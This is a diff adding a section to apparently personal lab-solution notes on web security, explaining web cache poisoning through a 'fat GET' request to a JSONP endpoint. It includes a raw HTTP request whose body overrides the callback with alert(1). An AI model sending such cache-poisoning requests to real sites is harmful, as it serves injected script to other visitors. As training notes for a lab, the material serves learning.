@@ -402,6 +402,22 @@ X-Forwarded-Host: YOUR-EXPLOIT-SERVER-ID.exploit-server.net
 
 ---
 
+### Web cache poisoning via a fat GET request
+
+**Methodology:** `/js/geolocate.js?callback=...` is JSONP. A duplicate `callback` sent in the request body overrides the function name in the response, but the cache key only uses the query-string `callback`. Send a "fat GET" (GET with a body) so the cached response contains your JS while the key stays the clean URL.
+
+**Payload(s):**
+
+Fat GET — query-string callback keeps the cache key, body callback poisons the response:
+```
+GET /js/geolocate.js?callback=setCountryCookie HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+
+callback=alert(1)
+```
+
+---
+
 ## Insecure deserialization
 
 ### Arbitrary object injection in PHP
